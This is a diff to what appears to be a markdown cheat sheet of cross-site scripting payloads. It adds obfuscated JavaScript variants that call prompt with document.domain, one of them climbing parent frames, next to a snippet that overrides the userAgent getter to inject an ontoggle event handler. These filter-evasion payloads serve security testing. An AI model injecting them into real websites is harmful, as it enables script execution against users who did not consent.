@@ -281,7 +281,12 @@ function x(s){return`${s.domain}`;}var y=document;var z=x(y);prompt`${z}`;
 ```
 function w(s){return`${s.domain}`;}var x=window;var y=x.document;var z=w(y);x.prompt`${z}`;
 ```
-
+```
+function t(r,s){r.prompt`${s.domain}`;};t(window,document);
+```
+```
+var x=this;var i=0;do{x=x.parent;++i;}while(i<10);var t=v=>prompt`${v.domain}`;t(x.document);
+```
 ## Override the getter for User Agent is pulled from browser vs header
 ```javascript
 navigator.__defineGetter__('userAgent',function(){return '<details open ontoggle=prompt(\'asdf\')>'});navigator.userAgent
